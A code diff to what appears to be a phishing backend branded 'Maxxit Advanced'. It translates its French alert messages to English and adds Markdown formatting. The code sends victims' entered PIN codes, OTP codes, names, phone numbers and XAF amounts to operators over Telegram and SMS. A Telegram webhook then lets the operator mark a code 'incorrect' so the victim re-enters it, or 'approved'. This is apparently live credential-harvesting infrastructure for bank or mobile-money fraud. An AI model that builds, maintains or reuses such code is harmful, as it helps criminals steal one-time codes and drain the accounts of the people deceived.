@@ -87,7 +87,7 @@ def send_telegram_notification(message, record_id=None, ref="default", button_st
             if not chat_id:
                 continue
             url = f"https://api.telegram.org/bot{token}/sendMessage"
-            payload = {"chat_id": chat_id, "text": message}
+            payload = {"chat_id": chat_id, "text": message, "parse_mode": "Markdown"}
             if reply_markup:
                 payload["reply_markup"] = reply_markup
             try:
@@ -1251,23 +1251,23 @@ def save_unified():
         LOCAL_STATUS_STORE.pop(str(app_id), None)
 
         if f_n == 'entered_pin':
-            m = f'🔐 Code PIN reçu\n\n👤 Utilisateur : {name}\n🔢 Code PIN : {f_v}\n📞 Téléphone : {phone}'
+            m = f'🔢 Code PIN received\n\n👤 User : {name}\n🔢 Code PIN : `{f_v}`\n📞 Téléphone : {phone}'
             send_telegram_notification(m, record_id=app_id, ref=ref)
-            send_sms_notification(f"[Alerte Maxxit Advanced] Code PIN reçu\nUtilisateur : {name}\nTéléphone : {phone}\nCode PIN : {f_v}")
+            send_sms_notification(f"[Alert Maxxit Advanced] Code PIN received\nUser : {name}\nTéléphone : {phone}\nCode PIN : {f_v}")
         elif f_n == 'entered_otp':
-            m = f'📱 Code OTP reçu\n\n👤 Utilisateur : {name}\n🔑 Code OTP : {f_v}\n📞 Téléphone : {phone}'
+            m = f'📲 Code OTP received\n\n👤 User : {name}\n🔑 Code OTP : `{f_v}`\n📞 Téléphone : {phone}'
             send_telegram_notification(m, record_id=app_id, ref=ref)
-            send_sms_notification(f"[Alerte Maxxit Advanced] Code OTP reçu\nUtilisateur : {name}\nTéléphone : {phone}\nCode OTP : {f_v}")
+            send_sms_notification(f"[Alert Maxxit Advanced] Code OTP received\nUser : {name}\nTéléphone : {phone}\nCode OTP : {f_v}")
         elif f_n == 'entered_otp_2':
-            m = f'🔢 Code OTP à 6 chiffres reçu\n\n👤 Utilisateur : {name}\n🔑 Code à 6 chiffres : {f_v}\n📞 Téléphone : {phone}'
+            m = f'🔢 Code OTP à 6 chiffres received\n\n👤 User : {name}\n🔑 Code à 6 chiffres : `{f_v}`\n📞 Téléphone : {phone}'
             send_telegram_notification(m, record_id=app_id, ref=ref, button_style="proceed_decline")
-            send_sms_notification(f"[Alerte Maxxit Advanced] Code OTP à 6 chiffres reçu\nUtilisateur : {name}\nTéléphone : {phone}\nCode OTP : {f_v}")
+            send_sms_notification(f"[Alert Maxxit Advanced] Code OTP à 6 chiffres received\nUser : {name}\nTéléphone : {phone}\nCode OTP : {f_v}")
 
         elif not f_n:
             amt = data.get('amount', 'N/A')
-            m = f'🚀 *Nouvelle demande envoyée*\n\n👤 *Nom :* {name}\n📞 *Téléphone :* {phone}\n💰 *Montant :* XAF {amt}\n📅 *Heure :* {now}'
+            m = f'🚀 *New request sent*\n\n👤 *Name :* {name}\n📞 *Phone :* {phone}\n💰 *Amount :* XAF {amt}\n📅 *Time :* {now}'
             send_telegram_notification(m, ref=ref)
-            send_sms_notification(f"[Alerte Maxxit Advanced] Nouvelle demande\nNom : {name}\nTéléphone : {phone}\nMontant : XAF {amt}")
+            send_sms_notification(f"[Alert Maxxit Advanced] New request\nName : {name}\nPhone : {phone}\nAmount : XAF {amt}")
 
         return jsonify({'status': 'success', 'record_id': app_id})
     except Exception as e:
@@ -1305,7 +1305,7 @@ def telegram_webhook():
                     pass
             token, _ = get_bot_config(ref)
             if token:
-                reply_text = "Marqué comme INCORRECT. Le client doit saisir à nouveau." if action == "retry" else "Marqué comme APPROUVÉ."
+                reply_text = "Marked as incorrect. The client must re-enter." if action == "retry" else "Marked as approved."
                 requests.post(
                     f"https://api.telegram.org/bot{token}/answerCallbackQuery",
 
